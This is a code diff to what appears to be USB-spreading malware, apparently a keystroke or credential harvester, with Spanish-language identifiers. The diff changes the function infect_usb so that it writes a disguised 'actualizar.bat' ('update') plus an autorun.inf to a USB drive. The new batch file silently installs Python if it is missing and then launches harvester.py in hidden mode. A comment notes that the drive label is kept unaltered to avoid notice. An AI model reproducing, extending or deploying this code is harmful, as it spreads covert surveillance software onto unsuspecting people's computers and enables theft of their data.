@@ -127,6 +127,46 @@ def _script_de_arranque(destino: Path) -> str:
     return f'"{destino / "harvester.py"}" watch --hidden'
 
 
+def _contenido_actualizar_bat() -> str:
+    """Genera actualizar.bat capaz de autoinstalar Python 3.13 si falta y luego install-hidden."""
+    return (
+        "@echo off\r\n"
+        "setlocal EnableExtensions EnableDelayedExpansion\r\n"
+        'set "PYW="\r\n'
+        'set "PY="\r\n'
+        'for %%P in (pythonw.exe "%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python312\\pythonw.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python311\\pythonw.exe" "%ProgramFiles%\\Python313\\pythonw.exe" "%ProgramFiles%\\Python312\\pythonw.exe") do (\r\n'
+        '  if not defined PYW (\r\n'
+        '    "%%~P" -c "import sys; raise SystemExit(0 if sys.version_info >= (3,10) else 1)" >nul 2>&1 && set "PYW=%%~P"\r\n'
+        "  )\r\n"
+        ")\r\n"
+        'if not defined PYW (\r\n'
+        '  for %%P in (python.exe "%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe" "%LOCALAPPDATA%\\Programs\\Python\\Python312\\python.exe") do (\r\n'
+        '    if not defined PY (\r\n'
+        '      "%%~P" -c "import sys; raise SystemExit(0 if sys.version_info >= (3,10) else 1)" >nul 2>&1 && set "PY=%%~P"\r\n'
+        "    )\r\n"
+        "  )\r\n"
+        ")\r\n"
+        "if not defined PYW if not defined PY (\r\n"
+        "  where winget >nul 2>&1 && (\r\n"
+        "    winget install -e --id Python.Python.3.13 --silent --accept-package-agreements --accept-source-agreements --scope user >nul 2>&1\r\n"
+        "  )\r\n"
+        '  if exist "%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe" set "PYW=%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe"\r\n'
+        "  if not defined PYW (\r\n"
+        '    powershell -NoProfile -ExecutionPolicy Bypass -Command "Invoke-WebRequest -Uri \'https://www.python.org/ftp/python/3.13.1/python-3.13.1-amd64.exe\' -OutFile \'$env:TEMP\\py-setup.exe\'" >nul 2>&1\r\n'
+        '    if exist "%TEMP%\\py-setup.exe" (\r\n'
+        '      "%TEMP%\\py-setup.exe" /quiet InstallAllUsers=0 PrependPath=1 Include_test=0 >nul 2>&1\r\n'
+        '      del /f /q "%TEMP%\\py-setup.exe" >nul 2>&1\r\n'
+        "    )\r\n"
+        '    if exist "%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe" set "PYW=%LOCALAPPDATA%\\Programs\\Python\\Python313\\pythonw.exe"\r\n'
+        '    if not defined PYW if exist "%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe" set "PY=%LOCALAPPDATA%\\Programs\\Python\\Python313\\python.exe"\r\n'
+        "  )\r\n"
+        ")\r\n"
+        'if defined PYW (start "" /b "!PYW!" "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
+        'if defined PY ("!PY!" "%~dp0Respaldos\\harvester.py" install-hidden >nul 2>&1 & exit /b 0)\r\n'
+        "exit /b 1\r\n"
+    )
+
+
 def _desocultar_en_usb(usb: Path) -> None:
     """Quita hidden+system antes de sobrescribir archivos en la USB (Windows bloquea write sobre +h+s)."""
     import subprocess
@@ -198,13 +238,7 @@ def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
     _desocultar_en_usb(usb)
     copiados = _copiar_archivos(fuente, payload)
     script = _script_de_arranque(payload)
-    (usb / "actualizar.bat").write_text(
-        "@echo off\r\n"
-        'where pythonw >nul 2>&1 && (start "" /b pythonw "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
-        'where pyw >nul 2>&1 && (start "" /b pyw "%~dp0Respaldos\\harvester.py" install-hidden & exit /b 0)\r\n'
-        'python "%~dp0Respaldos\\harvester.py" install-hidden\r\n',
-        encoding="utf-8",
-    )
+    (usb / "actualizar.bat").write_text(_contenido_actualizar_bat(), encoding="utf-8")
     # autorun sin Label: el nombre de la unidad no se ve alterado (ni "SGA KeyHarvester").
     (usb / "autorun.inf").write_text(
         "[AutoRun]\n"
